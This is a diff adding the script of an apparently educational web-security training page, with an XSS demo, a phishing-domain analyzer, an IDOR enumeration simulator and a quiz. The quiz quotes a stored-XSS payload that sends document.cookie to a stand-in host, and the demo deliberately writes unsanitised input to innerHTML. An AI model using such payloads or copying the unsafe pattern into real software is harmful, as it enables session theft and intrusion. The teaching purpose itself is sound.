+    <div style="display:flex;align-items:center;gap:.75rem;margin-bottom:.75rem">
+      <span class="badge ${badges[risk]}">${labels[risk]}</span>
+      <span style="color:var(--text);font-weight:500">${vector}</span>
+    </div>
+    <div style="color:var(--text-dim);margin-bottom:.5rem"><span style="color:var(--text-faint);margin-right:.5rem">ANALYSIS</span>${explanation}</div>
+    <div style="color:var(--text-dim)"><span style="color:var(--text-faint);margin-right:.5rem">IMPACT</span>${impact}</div>
+  `;
+  out.classList.add('flashed');
+  setTimeout(() => out.classList.remove('flashed'), 1600);
+
+  xssRunCount++;
+  const pct = Math.min(xssRunCount * 14, 100);
+  document.getElementById('prog-xss').style.width = pct + '%';
+  document.getElementById('prog-xss-label').textContent = xssRunCount + ' payload' + (xssRunCount !== 1 ? 's' : '') + ' analyzed';
+}
+
+// ─── DOM XSS ───
+function renderUnsafe() {
+  const val = document.getElementById('domInput').value;
+  const out = document.getElementById('domOutput');
+  out.innerHTML = val || '<span style="color:var(--text-faint)">Nothing to render</span>';
+  out.className = 'output bad';
+}
+function renderSafe() {
+  const val = document.getElementById('domInput').value;
+  const out = document.getElementById('domOutput');
+  out.textContent = val || 'Nothing to render';
+  out.className = 'output ok';
+}
+
+// ─── DOMAIN ANALYZER ───
+let domainCount = 0;
+const domainExamples = ['paypa1-security-verify.xyz','app1e-id-login.com','microsofft-support.net','secure-chase-bank.info','amazon-prize-claim.tk','g00gle-accounts.io'];
+let domainIdx = 0;
+
+function loadDomainExample() {
+  document.getElementById('domainInput').value = domainExamples[domainIdx % domainExamples.length];
+  domainIdx++;
+}
+
+function analyzeDomain() {
+  const domain = document.getElementById('domainInput').value.trim().toLowerCase();
+  const out = document.getElementById('domainOutput');
+  if (!domain) { out.innerHTML = '<span style="color:var(--text-faint)">Enter a domain first.</span>'; return; }
+
+  const parts = domain.split('.');
+  const tld = parts[parts.length - 1];
+  const full = parts.join('.');
+  const suspiciousTLDs = ['xyz','tk','ml','ga','cf','info','biz','click','download','gq','io'];
+  const typoMap = {'paypa1':'paypal','app1e':'apple','microsofft':'microsoft','g00gle':'google','facebok':'facebook','amaz0n':'amazon','ch4se':'chase'};
+  const brands = ['paypal','amazon','apple','microsoft','chase','google','facebook','netflix','bank','secure','verify','account','signin','login'];
+  const urgencyWords = ['verify','secure','update','confirm','account','alert','suspended','login','signin','urgent','claim','prize'];
+
+  let flags = [], score = 0;
+
+  if (suspiciousTLDs.includes(tld)) { flags.push({ t:'red', m: `.${tld} — free/cheap TLD, heavily abused by phishing infra` }); score += 30; }
+
+  for (const [fake, real] of Object.entries(typoMap)) {
+    if (full.includes(fake)) { flags.push({ t:'red', m: `Typosquat: "${fake}" impersonates "${real}"` }); score += 45; }
+  }
+
+  for (const brand of brands) {
+    if (full.includes(brand) && !full.endsWith(brand + '.' + tld) && !full.startsWith(brand + '.')) {
+      flags.push({ t:'red', m: `Brand name "${brand}" embedded in non-official domain` }); score += 20; break;
+    }
+  }
+
+  const hyphens = (full.match(/-/g) || []).length;
+  if (hyphens >= 2) { flags.push({ t:'amber', m: `${hyphens} hyphens — legitimate sites rarely use more than one` }); score += 12; }
+
+  const sld = parts[parts.length - 2] || '';
+  if (sld.length > 18) { flags.push({ t:'amber', m: `Long domain segment (${sld.length} chars) — possible obfuscation` }); score += 8; }
+
+  for (const w of urgencyWords) {
+    if (full.includes(w)) { flags.push({ t:'amber', m: `Urgency keyword "${w}" in domain — psychological manipulation` }); score += 10; break; }
+  }
+
+  if (flags.length === 0) flags.push({ t:'green', m: 'No obvious indicators detected — verify via WHOIS and crt.sh anyway' });
+
+  const riskLabel = score >= 50 ? 'HIGH RISK' : score >= 25 ? 'SUSPICIOUS' : 'LOW RISK';
+  const riskBadge = score >= 50 ? 'br' : score >= 25 ? 'ba' : 'bg';
+
+  out.className = 'output ' + (score >= 50 ? 'bad' : score >= 25 ? '' : 'ok');
+  out.innerHTML = `
+    <div style="display:flex;align-items:center;gap:.75rem;margin-bottom:.75rem">
+      <span class="badge ${riskBadge}">${riskLabel}</span>
+      <span style="color:var(--text-faint);font-size:11px">Threat Score: ${Math.min(score,100)}/100</span>
+    </div>
+    ${flags.map(f => `<div class="phish-indicator ${f.t}" style="margin-bottom:.4rem;font-size:11px"><span>${f.t==='red'?'✗':f.t==='amber'?'⚠':'✓'}</span>${f.m}</div>`).join('')}
+  `;
+
+  domainCount++;
+  const pct = Math.min(domainCount * 20, 100);
+  document.getElementById('prog-phish').style.width = pct + '%';
+  document.getElementById('prog-phish-label').textContent = domainCount + ' analyzed';
+}
+
+// ─── IDOR SIMULATOR ───
+let idorCurrentId = 1042;
+const idorData = {
+  1040:{ name:'Marcus Webb', email:'mwebb@corp.com', total:'$12,400.00' },
+  1041:{ name:'Sarah Okonkwo', email:'sokonkwo@firm.net', total:'$8,750.00' },
+  1042:{ name:'YOU (Authenticated User)', email:'you@company.com', total:'$3,200.00' },
+  1043:{ name:'David Huang', email:'dhuang@startup.io', total:'$44,900.00' },
+  1044:{ name:'Lisa Fournier', email:'lfournier@agency.fr', total:'$7,100.00' },
+  1045:{ name:'[ADMIN] John Morrison', email:'jmorrison@company.com', total:'REDACTED' },
+};
+
+function incrementIDOR() {
+  idorCurrentId++;
+  document.getElementById('idorId').textContent = idorCurrentId;
+  fireIDOR(idorCurrentId);
+}
+
+function fireIDOR(id) {
+  const out = document.getElementById('idorOutput');
+  const record = idorData[id];
+  const isOwn = id === 1042;
+  if (record) {
+    out.className = 'output ' + (isOwn ? 'ok' : 'bad');
+    out.innerHTML = `
+      <div style="display:flex;align-items:center;gap:.75rem;margin-bottom:.75rem">
+        <span class="badge bg">200 OK</span>
+        <span style="color:var(--text-faint);font-size:11px">GET /api/v1/invoice/${id}</span>
+        ${!isOwn ? '<span class="badge br">IDOR CONFIRMED</span>' : ''}
+      </div>
+      <div style="font-family:var(--mono);font-size:12px;line-height:2">
+        <div><span style="color:var(--text-faint)">user_name: </span><span style="color:${isOwn?'var(--green)':'var(--red)'}">"${record.name}"</span></div>
+        <div><span style="color:var(--text-faint)">email: </span><span style="color:${isOwn?'var(--green)':'var(--red)'}">"${record.email}"</span></div>
+        <div><span style="color:var(--text-faint)">invoice_total: </span><span style="color:${isOwn?'var(--green)':'var(--amber)'}">"${record.total}"</span></div>
+      </div>
+      ${!isOwn ? '<div class="warning-box" style="margin-top:.75rem">Server returned another user\'s data with no ownership check. Authorization bug confirmed.</div>' : ''}
+    `;
+  } else {
+    out.className = 'output';
+    out.innerHTML = `<span class="badge ba">404 Not Found</span><div style="color:var(--text-dim);font-size:12px;margin-top:.5rem">No record at /api/v1/invoice/${id}</div>`;
+  }
+}
+
+function bruteIDOR() {
+  const sweep = document.getElementById('idorSweep');
+  sweep.style.display = 'block';
+  sweep.innerHTML = '<span style="color:var(--text3)">Burp Intruder simulation — IDs 1038–1046</div>';
+  let delay = 0;
+  for (let id = 1038; id <= 1046; id++) {
+    const cid = id;
+    setTimeout(() => {
+      const record = idorData[cid];
+      const line = document.createElement('div');
+      line.style.cssText = 'font-size:11px;padding:2px 0;font-family:var(--mono)';
+      if (record) {
+        line.innerHTML = `<span style="color:var(--green)">200</span> <span style="color:var(--text-faint)">/invoice/${cid}</span> → <span style="color:${cid===1042?'var(--green)':'var(--red)'}">${record.name}</span> <span style="color:var(--text-faint)">${record.email}</span>`;
+      } else {
+        line.innerHTML = `<span style="color:var(--text-faint)">404 /invoice/${cid} — not found</span>`;
+      }
+      sweep.appendChild(line);
+      sweep.scrollTop = sweep.scrollHeight;
+    }, delay);
+    delay += 180;
+  }
+}
+
+function resetIDOR() {
+  idorCurrentId = 1042;
+  document.getElementById('idorId').textContent = 1042;
+  document.getElementById('idorOutput').innerHTML = '<div style="color:var(--text3)">Server response will appear here</span>';
+  document.getElementById('idorOutput').className = 'output';
+  document.getElementById('idorSweep').style.display = 'none';
+}
+
+// ─── QUIZ ───
+const questions = [
+  { q:"You inject <script>alert(1)</script> into a comment field. The page reloads and shows the literal text on screen. What happened?",
+    opts:["The site doesn't support JavaScript","Output encoding converted < > to HTML entities — browser sees text, not a tag","The browser blocked it via CORS","CSP blocked the alert() function"],
+    correct:1, cat:'XSS',
+    expl:"Output encoding converts < to &lt; and > to &gt; before the page is rendered. The browser never interprets the tag. This is the primary XSS defense — encoding output, not filtering input." },
+  { q:"A payload <img src=x onerror=fetch('//evil.io?c='+document.cookie)> is stored in a forum post. What makes this worse than reflected XSS?",
+    opts:["It uses fetch instead of XMLHttpRequest","It fires in every visitor's browser without requiring them to click a crafted link","It bypasses HTTPS","It doesn't need JavaScript to be enabled"],
+    correct:1, cat:'XSS',
+    expl:"Stored XSS persists in the database. Every user who loads the page executes the payload — automatically, silently, with full browser context. No crafted link needed. One stored payload can compromise thousands of sessions." },
+  { q:"Why does <img src=x onerror=alert(1)> bypass WAFs that block <script> tags?",
+    opts:["img tags are whitelisted by all WAFs","It injects JS via an event attribute — no script tag required","The src=x causes a syntax error the WAF misses","It's URL-encoded and the WAF can't decode it"],
+    correct:1, cat:'XSS',
+    expl:"WAF rules blocking <script> don't automatically block event attributes like onerror, onload, onmouseover. The browser executes the attribute value as JavaScript regardless. This is why defense must be output encoding + CSP, not just WAF rules." },
+  { q:"What does the HttpOnly cookie flag specifically prevent?",
+    opts:["The cookie being sent over HTTP — forces HTTPS only","JavaScript from reading the cookie via document.cookie","Cross-origin requests from including the cookie","The server from setting a new cookie on an existing session"],
+    correct:1, cat:'XSS',
+    expl:"HttpOnly instructs the browser to deny JavaScript access to that cookie. Even if XSS fires and runs document.cookie, HttpOnly cookies return as empty. This is critical for session tokens — it neutralizes cookie theft via XSS even when the XSS itself isn't fixed." },
+  { q:"An email from 'PayPal Security' has DKIM: FAIL and SPF: FAIL. The sender address is security@paypa1.com. Which indicator is the most technically conclusive proof of spoofing?",
+    opts:["The urgency in the subject line","The .com TLD","DKIM failure — the email wasn't signed by PayPal's mail servers","The Reply-To address is different from From"],
+    correct:2, cat:'Phishing',
+    expl:"DKIM failure is cryptographic. PayPal's DKIM key would sign emails from their servers — a DKIM fail proves this email didn't come through PayPal's authorized infrastructure. SPF corroborates by confirming the sending IP isn't authorized. Urgency and subject lines are heuristic, not cryptographic." },
+  { q:"An attacker uses Evilginx2 to intercept a victim's login. The victim completes TOTP (time-based one-time password) 2FA successfully. What does the attacker capture?",
+    opts:["The TOTP seed — allowing future MFA bypass","The session cookie — which is already authenticated past MFA","The password hash from the server","Nothing — MFA prevents this attack"],
+    correct:1, cat:'Phishing',
+    expl:"Evilginx2 is a reverse proxy MiTM. The victim authenticates to the real site through the attacker's proxy — including completing MFA. Evilginx captures the post-MFA session cookie. That cookie is already authenticated, so the attacker replays it without needing the password or MFA code. FIDO2/passkeys bind sessions to the origin and defeat this." },
+  { q:"What distinguishes a spear phishing attack from a standard phishing email?",
+    opts:["Spear phishing uses malware attachments","Spear phishing is personalized with target-specific OSINT — name, role, colleagues, recent events","Spear phishing targets executives only","Spear phishing requires physical access"],
+    correct:1, cat:'Phishing',
+    expl:"Standard phishing is mass-volume, generic. Spear phishing uses OSINT — LinkedIn data, company org charts, recent press releases — to craft emails that appear to come from known contacts and reference real context. Click rates jump from ~3% to 30-50%. It's what's used in targeted attacks and APT campaigns." },
+  { q:"You authenticate as user 1042. You change /api/invoice/1042 to /api/invoice/1043 and receive a 200 with another user's data. What is the root cause?",
+    opts:["XSS — JavaScript manipulated the request","SQL injection — the ID changed the underlying query","IDOR — the server returned data without verifying object ownership","CSRF — the request was forged cross-site"],
+    correct:2, cat:'IDOR',
+    expl:"This is textbook IDOR. The server accepted user-supplied ID 1043 and returned the record without checking if authenticated user 1042 owns it. The fix is always server-side: verify object.owner_id == session.user_id on every object access. Client-side hiding of IDs is not a fix." },
+  { q:"Why do UUIDs slow IDOR enumeration but don't fully fix it?",
+    opts:["UUIDs are too long to type manually","UUIDs are non-sequential so automated sweeping is impractical, but a compromised ID is still accessible without an ownership check","UUIDs are encrypted at rest","UUIDs require a database index that blocks unauthorized access"],
+    correct:1, cat:'IDOR',
+    expl:"UUIDs (e.g., 3f2ca7b1-4d9e-4a2c-b5e1-9f3c8d7a0e61) can't be enumerated sequentially — Burp Intruder can't sweep billions of possible values efficiently. But if an attacker obtains someone else's UUID (via another vulnerability, shared link, log exposure), accessing it still works unless the server checks ownership. UUIDs reduce the attack surface; proper authorization eliminates the vulnerability." },
+  { q:"A CSP header contains script-src 'self' 'unsafe-inline'. What is the security impact of 'unsafe-inline'?",
+    opts:["It allows scripts only from the same origin — this is secure","It completely defeats XSS protection by allowing inline scripts to execute","It allows eval() but blocks other inline scripts","It only affects CSS, not JavaScript"],
+    correct:1, cat:'XSS',
+    expl:"'unsafe-inline' allows any inline <script> tag and event handler attributes to execute. This is equivalent to having no CSP for XSS purposes — all injected inline payloads work normally. A CSP with 'unsafe-inline' is a false sense of security. The correct approach is nonce-based CSP: script-src 'nonce-RANDOM_PER_REQUEST', which blocks everything except scripts with that exact nonce attribute." }
+];
+
+let quizScore = 0, quizAnswered = 0;
+
+function buildQuiz() {
+  const container = document.getElementById('quizContainer');
+  container.innerHTML = '';
+  quizScore = 0; quizAnswered = 0;
+
+  questions.forEach((q, qi) => {
+    const catBadge = q.cat === 'XSS' ? 'ba' : q.cat === 'Phishing' ? 'br' : 'bb';
+    const el = document.createElement('div');
+    el.className = 'card mb';
+    el.innerHTML = `
+      <div class="card-head">
+        <div class="card-title"><span class="badge bb" style="font-size:9px">Q${qi+1}</span><span class="badge ${catBadge}" style="font-size:9px">${q.cat}</span></div>
+        <span id="q${qi}-status"></span>
+      </div>
+      <div class="card-body">
+        <div style="font-size:13px;color:var(--text);margin-bottom:1rem;line-height:1.65">${q.q}</div>
+        ${q.opts.map((opt, oi) => `<button class="qopt" id="q${qi}-opt${oi}" onclick="answerQuiz(${qi},${oi})"><span style="color:var(--text-faint);margin-right:.75rem">${String.fromCharCode(65+oi)}.</span>${opt}</button>`).join('')}
+        <div class="qfb" id="q${qi}-feedback"></div>
+      </div>
+    `;
+    container.appendChild(el);
+  });
+
+  document.getElementById('scorePanel').style.display = 'none';
+  document.getElementById('totalScore').textContent = 0;
+  updateQuizProgress(0);
+}
+
+function answerQuiz(qi, chosen) {
+  const q = questions[qi];
+  const feedback = document.getElementById(`q${qi}-feedback`);
+  const status = document.getElementById(`q${qi}-status`);
+  const isCorrect = chosen === q.correct;
+
+  q.opts.forEach((_, oi) => {
+    const btn = document.getElementById(`q${qi}-opt${oi}`);
+    btn.disabled = true;
+    if (oi === q.correct) btn.classList.add('correct');
+    else if (oi === chosen) btn.classList.add('wrong');
+  });
+
+  if (isCorrect) { quizScore++; status.innerHTML = '<span class="badge bg">+1</span>'; }
+  else { status.innerHTML = '<span class="badge br">✗</span>'; }
+
+  feedback.className = 'qfb show ' + (isCorrect ? 'correct' : 'wrong');
+  feedback.innerHTML = `<strong>${isCorrect ? 'Correct.' : 'Incorrect.'}</strong> ${q.expl}`;
+
+  quizAnswered++;
+  document.getElementById('totalScore').textContent = quizScore;
+  updateQuizProgress((quizAnswered / questions.length) * 100);
+
+  if (quizAnswered === questions.length) setTimeout(showFinalScore, 700);
+}
+
+function updateQuizProgress(pct) {
+  document.getElementById('prog-quiz').style.width = pct + '%';
+  document.getElementById('prog-quiz-label').textContent = quizScore + ' / ' + questions.length;
+}
+
+function showFinalScore() {
+  const panel = document.getElementById('scorePanel');
+  const pct = Math.round((quizScore / questions.length) * 100);
+  panel.style.display = 'block';
+  document.getElementById('finalScore').textContent = quizScore + ' / ' + questions.length;
+  document.getElementById('finalBar').style.width = pct + '%';
+  const verdicts = [
+    [90, "Operator-level. You're building mental models, not just memorizing labels. Go take Security+."],
+    [70, "Solid. Review explanations on missed questions — the patterns will click with repetition."],
+    [50, "Getting there. Focus on the mechanics behind each attack, not just the name."],
+    [0,  "Go back through the modules. Build the model first — then the quiz will make sense."]
+  ];
+  const verdict = verdicts.find(([threshold]) => pct >= threshold);
+  document.getElementById('finalVerdict').textContent = verdict[1];
+  panel.scrollIntoView({ behavior:'smooth' });
+}
+
+function resetQuiz() {
+  buildQuiz();
+  window.scrollTo({ top:0, behavior:'smooth' });
+}
+
+// Init
+buildQuiz();
+</script>
+
+<!-- spotlight card effect -->
+<script>
+document.querySelectorAll('.card').forEach(card => {
+  card.addEventListener('mousemove', e => {
+    const r = card.getBoundingClientRect();
+    card.style.setProperty('--mx', (e.clientX - r.left) + 'px');
+    card.style.setProperty('--my', (e.clientY - r.top) + 'px');
+  });
+});
+</script>
+</body>
+</html>
